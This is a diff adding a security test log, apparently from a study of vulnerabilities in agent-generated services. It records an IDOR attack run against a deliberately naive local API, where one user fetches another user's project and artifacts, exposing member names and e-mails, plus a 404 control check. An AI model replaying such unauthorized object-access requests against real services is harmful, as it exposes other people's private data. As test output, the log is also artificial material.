@@ -1,0 +1,37 @@
+attack: A-IDOR-R (V2/CWE-639)
+target: naive http://localhost:3001
+run: 2026-12-03T19:33:06.006Z id 4a5518
+expected: EXPLOITED
+observed: 200, 200
+verdict: EXPLOITED
+note: unknown id -> 404; member e-mails in the response: yes
+
+--- attack: bob reads alice's project 1 ---
+REQUEST  GET http://localhost:3001/api/v1/projects/e42d1eef-1d49-4968-a9a9-8dfa2a644559
+  Authorization: Bearer eyJhbG...pYOodw
+  body: (none)
+RESPONSE 200 (18 ms, 1045 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 1045
+  x-powered-by: Express
+  body: {"id":"e42d1eef-1d49-4968-a9a9-8dfa2a644559","title":"AI-Agent Secure Pipeline Study","description":"Measures how secure-by-design prompting changes vulnerabilities in agent-generated services.","created_at":"2026-12-03T15:34:07.442Z","updated_at":"2026-12-03T15:34:07.442Z","revision_version":1,"artifact_counts":{"manuscripts":0,"videos":0,"repositories":0},"members":[{"id":"5c958639-5524-4394-b429-68b416470eb0","name":"Leo Park","email":"lpark@pp.example.edu","role":"student"},{"id":"f7a308c2-24b7-4d55-9f5b-c9efdcaec519","name":"Mia Chen","email":"mchen@pp.example.edu","role":"student"}],"academic_units":[{"id":"c-cs763-f26","unit_type":"course","code":"MET CS 763","name":"Secure Software Development","department":null,"term":"2026FALL2","program_id":"prog-mscis"},{"id":"lab-sail","unit_type":"lab","code":null,"name":"Secure AI Lab","department":"CS","term":null,"program_id":null},{"id":"prog-mscis","unit_type":"program","code":"MSCIS","name":"MS in Computer Information Systems","department":"CS","term":null,"program_id":null}]}
+
+--- attack: bob lists its artifacts ---
+REQUEST  GET http://localhost:3001/api/v1/projects/e42d1eef-1d49-4968-a9a9-8dfa2a644559/artifacts
+  Authorization: Bearer eyJhbG...pYOodw
+  body: (none)
+RESPONSE 200 (12 ms, 100 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 100
+  x-powered-by: Express
+  body: {"project_id":"e42d1eef-1d49-4968-a9a9-8dfa2a644559","manuscripts":[],"videos":[],"repositories":[]}
+
+--- control: unknown project id ---
+REQUEST  GET http://localhost:3001/api/v1/projects/00000000-0000-4000-8000-000000000000
+  Authorization: Bearer eyJhbG...pYOodw
+  body: (none)
+RESPONSE 404 (3 ms, 68 bytes)
+  content-type: application/json; charset=utf-8
+  content-length: 68
+  x-powered-by: Express
+  body: {"error":{"code":"project_not_found","message":"Project not found"}}
